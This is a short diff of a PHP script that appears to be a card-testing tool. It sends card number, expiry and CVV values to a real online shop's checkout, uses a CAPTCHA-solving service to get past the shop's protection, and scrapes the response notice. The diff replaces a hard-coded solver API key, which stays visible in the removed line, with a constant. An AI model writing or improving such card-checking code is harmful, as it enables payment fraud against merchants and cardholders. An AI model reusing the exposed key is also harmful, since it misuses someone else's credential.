@@ -117,7 +117,7 @@ if($mes < 10){
 
 
 
-$solver = new \Capsolver\CapsolverClient('CAP-5361C0C774F336BECC410D69E869566E');
+$solver = new \Capsolver\CapsolverClient(CAPSOLVER_API_KEY);
 
 $curl = ShopifyIa('hhttps://www.femailcreations.com/',''.$cc.'|'.$mes.'|'.$ano.'|'.$cvv.'', $solver);
 $result2 = GetStr($curl, '<p class="notice__text">', '</p>');
